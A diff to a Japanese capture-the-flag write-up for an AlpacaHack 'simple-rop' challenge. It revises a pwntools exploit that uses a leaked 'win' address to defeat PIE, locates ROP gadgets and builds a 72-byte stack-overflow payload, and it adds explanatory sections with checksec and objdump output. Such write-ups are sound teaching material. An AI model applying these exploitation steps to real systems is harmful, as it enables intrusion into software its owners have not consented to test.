@@ -52,13 +52,19 @@ io.recvuntil(b': ')
 win_addr = int(io.recvline().strip(), 16)
 
 elf.address = win_addr - elf.sym['win'] # 0x11ef
+
 log.info(f'base addr = {hex(elf.address)}')
 
-pop_rdi = elf.address + 0x11e9
-pop_rsi = elf.address + 0x11eb
-pop_rdx = elf.address + 0x11ed
+rop = ROP(elf)
+pop_rdi = rop.find_gadget(['pop rdi', 'ret']).address
+pop_rsi = rop.find_gadget(['pop rsi', 'ret']).address
+pop_rdx = rop.find_gadget(['pop rdx', 'ret']).address
 
-payload = b'\x00' * 72 # padding
+log.info(f'pop rdi; ret @ {hex(pop_rdi)}')
+log.info(f'pop rsi; ret @ {hex(pop_rsi)}')
+log.info(f'pop rdx; ret @ {hex(pop_rdx)}')
+
+payload = b'\x00' * 72
 payload += p64(pop_rdi) + p64(0xdeadbeefcafebabe)
 payload += p64(pop_rsi) + p64(0x1122334455667788)
 payload += p64(pop_rdx) + p64(0xabcdabcdabcdabcd)
@@ -122,7 +128,7 @@ gef➤  pattern search $rsp
 [+] Found at offset 72 (little-endian search) likely
 ```
 
-...するとoffsetは72だとわかる.
+するとoffsetは72だとわかる.
 
 ## 2.3. ROP-gadget
 
@@ -152,4 +158,59 @@ $ $objdump -d -Mintel ./chal
 ...
 ```
 
-## 2.4. 
+または `Pwntools::ROP::find_gadget()` を用いることでも探索する手間を省ける.
+
+```Python
+from pwn import *
+
+elf = ELF('./chal')
+rop = ROP(elf)
+
+pop_rdi = rop.find_gadget(['pop rdi', 'ret']).address
+pop_rsi = rop.find_gadget(['pop rsi', 'ret']).address
+pop_rdx = rop.find_gadget(['pop rdx', 'ret']).address
+
+log.info(f'pop rdi; ret @ {hex(pop_rdi)}')
+log.info(f'pop rsi; ret @ {hex(pop_rsi)}')
+log.info(f'pop rdx; ret @ {hex(pop_rdx)}')
+```
+
+## 2.4. PIEの解決
+実行ファイルにはPIEが存在するのでPIEを解決する必要がある.
+
+```bash
+$ pwn checksec ./chal
+[*] '/home/arch/alpacahack/simple-rop/chal'
+    Arch:       amd64-64-little
+    RELRO:      Full RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+    SHSTK:      Enabled
+    IBT:        Enabled
+    Stripped:   No
+```
+
+`win` アドレスがリークされるので実アドレスから `win` の静的アドレスを引けばベースアドレスを求められる.
+
+```Python
+from pwn import *
+
+io = process('./chal')
+elf = ELF("./chal")
+
+io.recvuntil(b': ')
+win_addr = int(io.recvline().strip(), 16)
+
+elf.address = win_addr - elf.sym['win'] # 0x11ef
+```
+
+```bash
+$ objdump -d -Mintel ./chal
+...
+00000000000011ef <win>:
+    11ef:       f3 0f 1e fa             endbr64
+	...
+```
+
+Pwntoolsのシンボル検索を用いなくても, ダンプから `win` の静的アドレスを直接把握することもできる.
